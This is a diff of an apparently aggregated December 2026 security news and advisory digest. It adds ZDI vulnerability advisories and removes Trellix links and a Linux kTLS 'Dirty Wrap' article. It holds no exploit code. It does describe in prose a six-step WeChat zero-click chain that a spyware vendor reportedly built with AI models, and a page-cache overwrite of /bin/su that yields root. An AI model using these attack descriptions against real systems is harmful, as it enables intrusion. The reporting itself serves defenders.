+### [Critical SonicWall SMA 1000 Series vulnerability being exploited](https://news.google.com/rss/articles/CBMihAFBVV95cUxQbXBxTmxKVFpzZjlvNXpSQ2lLdGhJMGEtOUhYYkhvRFIxWWdiWklkekU0NF9UTHhrSHNjY3FDdkRmWlVpNlNzdFRGZ3IzN2w1akRkRUlqYUgzbDIxR1Z0UDFUUFdidDF1eWxadEloRUhLNElxUnVDZDJUMHc3ZU15RG9jTU8?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
 ### [SonicWall SMA 1000 CVE-2026-152654, 9.8 flaw with possible active exploitation](https://news.google.com/rss/articles/CBMipgFBVV95cUxNcmgyM2hFcUNna0lGNnp5TzJSMnNUOThRVnNsMEZIZDFuMlB5b2VqalAxd1Q1Xy1lUWdMUFdkb1RVa3VIQ0lGNHRnZkhEb3piWGhKQ1MtSlNZV0Ytck5LYU52ZXJJRUF3a2x4M1dVZVNUZEFkNTFoX3B1ckZJS2ZHNl9rQkJZc0d1aGFFbnpwNjd0bTNxNzF4Ym1mY1kwbktId0VoUlRR?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · 3 sources · no text
@@ -3141,6 +3329,34 @@ The Backup extension for Plesk received a separate update fixing four high-sever
 
 It tells Plesk users to update the extension to build 1.8.13.666 and gives command-line install instructions for cases where the build has not yet reached the Plesk Extension Catalog.
 
+### [ZDI-26-1285: Apache Pinot create Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1285/)
+2026-12-18 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apache Pinot
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apache Pinot. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the implementation of the create method. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+Apache has issued an update to correct this vulnerability. More details can be found at: https://lists.apache.org/thread/d9mz03wlh1by1hkx490wm7q0r1foggho
+
+Disclosure Timeline
+
+2026-11-19 - Vulnerability reported to vendor
+
+2026-12-18 - Coordinated public release of advisory
+
+2026-12-18 - Advisory Updated
+
+Credit
+
+Rocco Calvi (@TecR0c) with TecSecurity
+
 ### [Critical ServiceNow AI Platform Bug Exploited in Attacks Allows Unauthenticated Code Execution](https://thehackernews.com/2026/12/critical-servicenow-ai-platform-bug.html)
 2026-12-18 · The Hacker News
 Evidence: press · single source · full text
@@ -3274,10 +3490,6 @@ VMware Telco Cloud Infrastructure 3.0 (vCenter component) - KB467817 (requires l
 "Update vCenter. Restrict write access to the backup repository to the account that vCenter uses to store backups and to the administrators who manage the repository," Broadcom said.
 
 (The story has been updated after publication to reflect the correct CVSS score associated with CVE-2026-149568. It is 8.8 and not 9.3 as previously stated. The error is regretted.)
-
-### [Trellix HX Zero-Day: Patch CVE-2026-13403 and Two Other Flaws, Check for Compromise](https://news.google.com/rss/articles/CBMiwwFBVV95cUxPdzhvRzdJNW9wZUNPZVU0YWt6aFhiT2lvVzZybHZtRGNDSWwzM2JwVXdkVHdNY050NFRVMDJTVkxfN0tVMXIzbHJhNHlRSTdBVExzMEZYY002OEZhQ2l4OXExbjk1SWw4ZlpPOXFRUnhfSHhRMHhCSkRPSGFwYVpqbjNnd0VTeXNkbFRqY3U1MHQyeWV3OWNMWm1kVlpUYTlPU0UxR0RwUVdhMmZTaTd6M2Nhb1JPRC1YVGY4b3FiV3BnbDA?oc=5)
-2026-12-18 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
 
 ### [Cisco patched a major VPN security hole in September, but didn’t tell customers until mid-December](https://www.csoonline.com/article/4262857/cisco-patched-a-major-vpn-security-hole-in-september-but-didnt-tell-customers-until-mid-december.html)
 2026-12-18 · CSO Online
@@ -4040,10 +4252,6 @@ Evidence: press · 4 sources · full text
 > Spyware vendor Candiru used AI tools to exploit a zero-click attack in WeChat’s Android messaging app, according to Citizen Lab researchers, who say this appears to be “the...
 
 Spyware vendor Candiru used AI tools to exploit a zero-click attack in WeChat’s Android messaging app, according to Citizen Lab researchers, who say this appears to be “the first public signal” that spyware companies are using powerful commercial models to develop attack chains. Citizen Lab said it discovered a webpage called “Panel – WeChat Server” in late September with iCandiru infrastructure as part of its AdFection investigation. The panel, which appeared to be vibe-coded, looked like a WeChat attack that allowed any visitor to fire the exploit at any WeChat number, although the researchers note they did not test this functionality. CitizenLab calls the attack BadFriend. The panel also included logs that detailed the vulnerabilities used in the attack chain and indicated the exploit had been fired at Android WeChat users in China, Israel, Finland and Yemen – although it’s not clear if any of the phones were infected. “We tested the full exploit chain end-to-end against version 8.0.79 of the WeChat app from WeChat’s website, as well as version 8.0.77 from the Google Play store, and successfully achieved execution of an APK file we crafted,” the researchers said in a Thursday report. They disclosed the bugs to WeChat’s developer, Tencent, on October 1, and Tencent pushed a server-side mitigation to block the exploit chain before releasing a patch for several vulnerabilities soon after. A Tencent spokesperson told us that the company is aware of the Citizen Lab report, but declined to say if any users’ devices were infected via BadFriend. “The impact was limited, and a full fix has been implemented,” the spokesperson said. “Users do not need to take any action and can continue using WeChat as normal.” Six bugs, six steps to RCE In total, the exploit chain involves six bugs and requires six steps to execute. The first two bugs are on the WeChat server: a URL validation bug, and an XML attribute injection bug. The first step in the exploit chain requires the attacker to update their public avatar photo with a specially crafted URL that contained quote characters to trigger a later XML attribute injection on the WeChat servers. Next, the attacker sends a friend request to the victim. “This causes the WeChat servers to unsafely concatenate the attacker’s specially crafted text into the XML tag that carries the friend request (SERVER-BUG-2), and send the XML tag to the victim,” the researchers explain. This injects an attacker-controlled duplicate fromusername attribute. The next four bugs – and steps in the attack chain – are in the WeChat Android app and include a flaw in a third-party library. Specifically: a SQL injection in WeChat’s friend request flow, a SQL injection in the SQLCipher library, a path traversal issue in WeChat download code, and a logic bug with hash verification of WeChat downloads. In step 3, the WeChat servers push the friend request with the crafted fromusername to the victim’s WeChat app. This triggers the SQL injection that causes the victim’s device to unsafely craft a SELECT query. The query invokes a function, sqlcipher_export, that is part of the third-party SQLCipher library used by WeChat, and this function contained a second SQL injection flaw that allowed the attacker to inject an INSERT query to modify the EnMicroMsg.db database. The SQLCipher injection, tracked as CVE-2026-51936, was fixed in the SQLCipher 4.15.0 release on April 28, but WeChat’s copy was out-of-date. In step 4, SQLCipher executes the sqlcipher_export function. The second SQL injection flaw in this library allowed the attacker to inject an INSERT query to modify the EnMicroMsg.db database and queue up files to download from an attacker-controlled server. Step 5 requires the victim to open WeChat for the download to occur. Instead of putting the downloads in a special folder, a path-traversal bug in WeChat’s downloader code allows the attacker to place the files at arbitrary paths in the app’s container, and then a logic bug allows the files to bypass hash-validation. So instead of Android reporting an error, the files are downloaded onto the victim’s device, allowing the attacker to implant a malicious version of XWeb, WeChat’s custom WebView, within WeChat. Finally – step 6 – the victim must again open the app to force WeChat to load the malicious version of XWeb. This gives the attacker remote code execution on the victim’s phone. In addition to using AI to develop the exploit, models were also “highly useful” in helping the security researchers analyze the attack chain and find the bugs in WeChat’s app. “We provided WeChat’s APK to a variety of open-source and frontier models, asked questions about the app’s functionality, and asked the AI to write scripts to assist us in reproducing elements of the vulnerabilities we found,” Citizen Lab wrote. “Understanding WeChat’s behaviour helped us identify and report the vulnerabilities being exploited by the attackers.” This, they noted, gives defenders an advantage. Even if the network logs or device forensics are incomplete, this type of information with an AI boost can provide more information about attacker approaches, and help with threat hunting in your own environment. Citizen Lab also urges WeChat users to upgrade to the latest version that has fixed all of the vulnerabilities detailed in their report. ®
-
-### [Trellix confirms hackers exploited critical flaw in HX security appliances, pushes automatic fix](https://news.google.com/rss/articles/CBMiowFBVV95cUxOSVFRUTczbTNrSkNIZHpBYloteFl2c18xNE9UV0YyRGJKTTZZUWc1UVBuRU05V1V5Z1ZjUGVTX3FxTncxUXlpMk1pQjJtdVkzbkJmYXJ2a21IZ0FXWDV3RWJiaGxuRmN0Nk5qbkNPMm9VUU9NNUYtWlpjbk1xZkRIaHJpT2twZVBIeW1fR2IwZXh2Y0N3bzNJcGZuSmVESWdualJB?oc=5)
-2026-12-17 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
 
 ### [Attackers Can Bypass Your Endpoint Security. They Can’t Bypass Intent.](https://arcticwolf.com/resources/blog/attackers-can-bypass-your-endpoint-security-they-cant-bypass-intent/)
 2026-12-17 · Arctic Wolf Blog · Arctic Wolf
@@ -5058,10 +5266,6 @@ Maureen MacGregor
 Madison Alexander PR
 
 maureen@madisonalexanderpr.com
-
-### [Trellix HX Console Flaw Lets Attackers Run Commands Without a Login: Confirm Hotfixes Now](https://news.google.com/rss/articles/CBMizAFBVV95cUxQeWZXbFYyT2FQc0p3MzdzRnFHdjZJOWt4eW9GQVlWaHEzRUJwbVE5NDZNMldUck5wMnMzNmhmZDFOMy03VUdmRG5TQUhrLTVtQ0s1a3c1bDZMWFVWY3pOZ2JmNGNIb1JzZWZmeEhzTl9tY1lIQWlGX2ZCaTJxOWhlTERIMGVPdlBZSW5xODluaXkyVHJRTVRZRjJBTXJmb3h4MUxKVkRRNUI3N2VZbVJURzdscFZndXloTVNZcHVTTHNhb0pKZk5OYnVRZWE?oc=5)
-2026-12-17 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
 
 ### [Inductive Automation Ignition](https://www.cisa.gov/news-events/ics-advisories/icsa-26-351-03)
 2026-12-17 · CISA Advisories
@@ -8113,6 +8317,390 @@ The JSON:API flaw is the fourth Drupal core vulnerability reported as exploited 
 
 Drupal credits Anthropic's OSS Scanner with discovering the flaw, alongside eight named reporters.
 
+### [ZDI-26-1284: VMware Workstation vmware-authd Use of Untrusted Environment Variable Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1284/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of VMware Workstation. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the VMware Authorization Service. The issue results from the use of an untrusted environment variable. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of SYSTEM.
+
+Additional Details
+
+VMware has issued an update to correct this vulnerability. More details can be found at: https://support.broadcom.com/web/ecx/support-content-notification/-/external/content/SecurityAdvisories/0/39937
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+2026-12-17 - Advisory Updated
+
+Credit
+
+Nicholas Zubrisky (@NZubrisky) of TrendAI Zero Day Initiative
+
+### [ZDI-26-1283: VMware Workstation vmware-authd Link Following Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1283/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of VMware Workstation Pro. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the VMware Authorization Service. By creating a drive redirection, an attacker can abuse the service to load a library from an unsecured location. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of SYSTEM.
+
+Additional Details
+
+VMware has issued an update to correct this vulnerability. More details can be found at: https://support.broadcom.com/web/ecx/support-content-notification/-/external/content/SecurityAdvisories/0/39937
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1282: VMware Workstation HGFS Link Following Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1282/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target guest system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of VMware Workstation. An attacker must first obtain the ability to execute low-privileged code on the target guest system in order to exploit this vulnerability.
+
+The specific flaw exists within the HGFS server's handling of the HGFS_OP_WRITE_WIN32_STREAM_V3 handler. By creating a junction, an attacker can abuse the service to create arbitrary files. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the current user on the host system.
+
+Additional Details
+
+VMware has issued an update to correct this vulnerability. More details can be found at: https://support.broadcom.com/web/ecx/support-content-notification/-/external/content/SecurityAdvisories/0/39937
+
+Disclosure Timeline
+
+2026-09-09 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+2026-12-17 - Advisory Updated
+
+Credit
+
+Dang Minh Quang of Viettel Cyber Security
+
+### [ZDI-26-1281: Siemens SICAM FSI Manager Hard-Coded Credentials Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1281/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of Siemens SICAM FSI Manager
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication on affected installations of Siemens SICAM FSI Manager. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the web-based user interface. The issue results from the use of hard-coded credentials. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Siemens has issued an update to correct this vulnerability. More details can be found at: https://cert-portal.siemens.com/productcert/html/ssa-376555.html
+
+Disclosure Timeline
+
+2026-08-04 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1280: Apple macOS USD File Parsing Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1280/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of USD files. The issue results from the lack of proper validation of user-supplied data, which can result in an integer overflow before writing to memory. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Apple has issued an update to correct this vulnerability. More details can be found at: https://support.apple.com/en-us/150145
+
+Disclosure Timeline
+
+2026-09-10 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1279: Apple macOS USD File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1279/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of USD files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Apple has issued an update to correct this vulnerability. More details can be found at: https://support.apple.com/en-us/150145
+
+Disclosure Timeline
+
+2026-09-10 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1278: Apple macOS PTX File Parsing Numeric Conversion Error Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1278/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of PTX files. The issue results from the lack of proper validation of user-supplied data, which can result in an incorrect calculation before writing to memory. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Apple has issued an update to correct this vulnerability. More details can be found at: https://support.apple.com/en-us/150145
+
+Disclosure Timeline
+
+2026-09-10 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1277: Clam AntiVirus UPX pefromupx Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1277/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Clam AntiVirus
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Clam AntiVirus. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the UPX unpacker. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the ClamAV process.
+
+Additional Details
+
+Clam AntiVirus has issued an update to correct this vulnerability. More details can be found at: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-clamav-multi-e93M3vdA
+
+Disclosure Timeline
+
+2026-10-21 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+2026-12-17 - Advisory Updated
+
+Credit
+
+Alex Williams from Pellera Technologies
+
+### [ZDI-26-1276: KeePassXC Browser Integration Incorrect Authorization Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1276/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of KeePassXC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of KeePassXC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the browser integration. The issue results from incorrect authorization. An attacker can leverage this vulnerability to disclose stored credentials, leading to further compromise.
+
+Additional Details
+
+KeePassXC has issued an update to correct this vulnerability. More details can be found at: https://github.com/keepassxreboot/keepassxc/pull/14045
+
+Disclosure Timeline
+
+2026-11-07 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1275: (Pwn2Own) LiteLLM GOOGLE_EXTERNAL_ACCOUNT_ALLOW_EXECUTABLES Security Feature Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1275/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass a security control on affected installations of LiteLLM
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass a security control on affected installations of LiteLLM. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the handling of sensitive environment variables. The issue results from an incomplete blocklist of restricted environment variable keys. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the service account.
+
+Additional Details
+
+LiteLLM has issued an update to correct this vulnerability. More details can be found at: https://github.com/advisories/GHSA-g5ff-637f-6q2m
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+2026-12-17 - Advisory Updated
+
+Credit
+
+Byung Young Yi (@yibarrack) of Out Of Bounds
+
+### [ZDI-26-1274: Dassault Systèmes eDrawings EPRT File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1274/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EPRT files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Dassault Systèmes has issued an update to correct this vulnerability. More details can be found at: https://www.3ds.com/trust-center/security/security-advisories/cve-2026-135195
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1273: Dassault Systèmes eDrawings EPRT File Parsing Improper Validation of Array Index Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1273/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EPRT files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated array. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Dassault Systèmes has issued an update to correct this vulnerability. More details can be found at: https://www.3ds.com/trust-center/security/security-advisories/cve-2026-135196
+
+Disclosure Timeline
+
+2026-09-24 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1272: Dassault Systèmes eDrawings EASM File Parsing Memory Corruption Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1272/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EASM files. The issue results from the lack of proper validation of user-supplied data, which can result in a memory corruption condition. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Dassault Systèmes has issued an update to correct this vulnerability. More details can be found at: https://www.3ds.com/trust-center/security/security-advisories/cve-2026-135197
+
+Disclosure Timeline
+
+2026-09-24 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1271: Dassault Systèmes eDrawings EPRT File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1271/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Dassault Syst��mes eDrawings. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EPRT files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Dassault Systèmes has issued an update to correct this vulnerability. More details can be found at: https://www.3ds.com/trust-center/security/security-advisories/cve-2026-135198
+
+Disclosure Timeline
+
+2026-09-24 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+### [ZDI-26-1270: Cisco Snort file find_and_extract_vba Out-of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1270/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Cisco Snort
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Cisco Snort. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the find_and_extract_vba method. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated object. An attacker can leverage this vulnerability in conjunction with other vulnerabilities to execute arbitrary code in the context of the service account.
+
+Additional Details
+
+Cisco has issued an update to correct this vulnerability. More details can be found at: https://bst.cisco.com/quickview/bug/CSCwq23367
+
+Disclosure Timeline
+
+2026-08-12 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
+2026-12-17 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1269: (0Day) Siemens SICAM FCM Configurator Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1269/)
+2026-12-17 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Siemens SICAM FCM Configurator
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Siemens SICAM FCM Configurator. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of AJAX requests. When parsing the name element, the process does not properly validate a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+08/04/26 - ZDI reported the vulnerability to the vendor08/04/26 - the vendor acknowledged the receipt of the report11/02/26 - the vendor communicated that the issue will be fixed in January 202711/19/26 - ZDI granted an extension until 12/16/26 and informed the vendor of the intention of publishing the case as a 0-day advisory
+
+-- Mitigation: https://cert-portal.siemens.com/productcert/html/ssa-924499.html
+
+Disclosure Timeline
+
+2026-08-04 - Vulnerability reported to vendor
+
+2026-12-17 - Coordinated public release of advisory
+
 ### [Hackers Exploit Critical FortiWeb Flaw to Plant Admin Backdoors that Survive Patching](https://thehackernews.com/2026/12/hackers-exploit-critical-fortiweb-flaw.html)
 2026-12-17 · The Hacker News · Fortinet
 Evidence: press · 6 sources · full text
@@ -8178,10 +8766,6 @@ The networking equipment major acknowledged that it became aware of active explo
 ### [Red Hat claims the 'grinch' issue isn't a Linux vulnerability](https://news.google.com/rss/articles/CBMimwFBVV95cUxPVHVUdmM4OXZpMjJBbFZQUnd1eC1UeG5hNWxwUWo5SU1IR01lcWJWRzJDaENaOEJWTmRHTVA0aV9GTVBrcEFCdHFpNUpPblZqem55Ujl1b2tRY19MdEVvNU5ta1Rydm1jcWxSVXdfMC15Q1JYVWxuOEVzdXEwT20zcGxrdkhlMUJ0TWNSN3pIRzA2MmdYU01FcGNxRQ?oc=5)
 2026-12-17 · Google News: Alert Logic
 Evidence: aggregator · aggregator only · no text
-
-### [Security Update for Trellix HX Appliances](https://news.google.com/rss/articles/CBMifEFVX3lxTE5XUzFKZ29EVjhRcWFXU2F5dktSRUhnRjRZVTdrWWw2Vk1KWXd2bWdEMFZLNlVsWjR3bDNTS1hGSXF1NTdVa2FWbjFJQlVkNTBVSjZZSWstdlRfMG0wZ2U5eDk3R0xYZ01JWkU5Nk03aGlxWmhfN0FMWjdmWTc?oc=5)
-2026-12-17 · Google News: Trellix · Trellix
-Evidence: aggregator · 3 sources · no text
 
 ### [Node.js 26.x Security Update (CVE-2026-143945)](https://sec.okta.com/articles/2026/12/nodejs-26-x-security-update-cve-2026-143945/)
 2026-12-17 · Okta Blog · Okta
@@ -8300,212 +8884,6 @@ He observed that reading decades-old code line by line is slow, expensive work, 
 On the plus side, this flaw requires direct internet access to allow an attacker to gain access, and that is something most Oracle databases do not have. However, he pointed out, “a firewall is nice, but it is not immunity.”
 
 Added David Shipley, CEO of Beauceron Security: “If you’re silly enough to expose your database server to the open internet, this is bad news.”
-
-### [New Linux 'Dirty Wrap' Exploit Lets Unprivileged Users Gain Root Across Major Distributions](https://thehackernews.com/2026/12/new-linux-dirty-wrap-exploit-lets.html)
-2026-12-17 · The Hacker News
-Evidence: press · 2 sources · full text
-
-> The Linux kernel project published the CVE yesterday, after fixes reached all supported stable kernels earlier this week, and a public exploit is now available
-
-A newly disclosed flaw in the Linux kernel, called Dirty Wrap, lets an unprivileged local user gain root on affected systems. A security researcher also reported using it to escape from Docker containers to the host under certain conditions.
-
-The flaw is tracked as CVE-2026-145930 and sits in kTLS, the part of the kernel that handles TLS encryption for programs. Its vulnerable code dates back to December 2018.
-
-The Linux kernel project published the CVE yesterday, after fixes reached all supported stable kernels earlier this week, and a public exploit is now available.
-
-Security researcher Juan Agustin Niccolini, who released the exploit, reported that it gained root access on 6 major Linux distribution families in their default configurations, including Ubuntu, Debian, Red Hat Enterprise Linux, and Fedora.
-
-Reaching root this way needs an attacker who can already run code on the machine, so it is not a remote, internet-based attack.
-
-The bug matters most where people who are not fully trusted can run code: shared servers, build runners, and the hosts behind containers and Kubernetes nodes. No attacks using it have been reported in public sources as of publication.
-
-In his oss-sec disclosure, Niccolini put the container risk at "host root at most, lateral movement between containers at least." The escape worked only where the host had already loaded the kTLS module, which some systems do on their own, and he reported as host root from a default Docker container with no added permissions on Ubuntu 22.04 and 24.04.
-
-kTLS lets a program hand its TLS encryption to the kernel. The flaw, as set out in the researcher's technical analysis, allows a program that can only read a file to make the kernel overwrite that file's page cache, the shared in-memory copy that every program reads and runs from. Writing over the cached copy of /bin/su, which runs as root, lets an unprivileged user turn the next use of su into a root shell.
-
-The change happens only in memory, so the file on disk is untouched, and a reboot or clearing the cache restores the original su. That also means disk-based integrity checks will not see the change on their own. The proof-of-concept code is public.
-
-A related problem in the same kTLS code, tracked as CVE-2024-0646 and fixed in January 2024, was patched in a way that left the deeper flaw in place.
-
